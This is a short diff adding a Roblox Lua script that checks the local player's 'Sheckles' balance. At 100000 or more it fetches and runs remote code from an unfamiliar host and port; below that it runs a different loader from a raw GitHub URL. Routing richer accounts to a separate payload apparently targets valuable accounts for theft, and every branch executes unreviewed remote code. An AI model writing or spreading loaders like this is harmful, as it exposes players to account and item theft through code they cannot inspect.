@@ -1,0 +1,59 @@
+local THRESHOLD = 100000
+
+
+
+local Players = game:GetService("Players")
+
+local player = Players.LocalPlayer
+
+
+
+local function getSheckles()
+
+    local leaderstats = player:FindFirstChild("leaderstats")
+
+    if not leaderstats then
+
+        return nil
+
+    end
+
+
+
+    local sheckles = leaderstats:FindFirstChild("Sheckles")
+
+    if not sheckles then
+
+        return nil
+
+    end
+
+
+
+    return sheckles.Value
+
+end
+
+
+
+local amount = getSheckles()
+
+
+
+if amount then
+
+    if amount >= THRESHOLD then
+
+        loadstring(game:HttpGet("http://e1.aurorix.net:20475/p/1320730791537278997"))()
+
+    else
+
+        loadstring(game:HttpGet("https://raw.githubusercontent.com/elputrachh/tokyo-loader/main/tokyo.lua"))()
+
+    end
+
+else
+
+    warn("Could not find Sheckles.")
+
+end
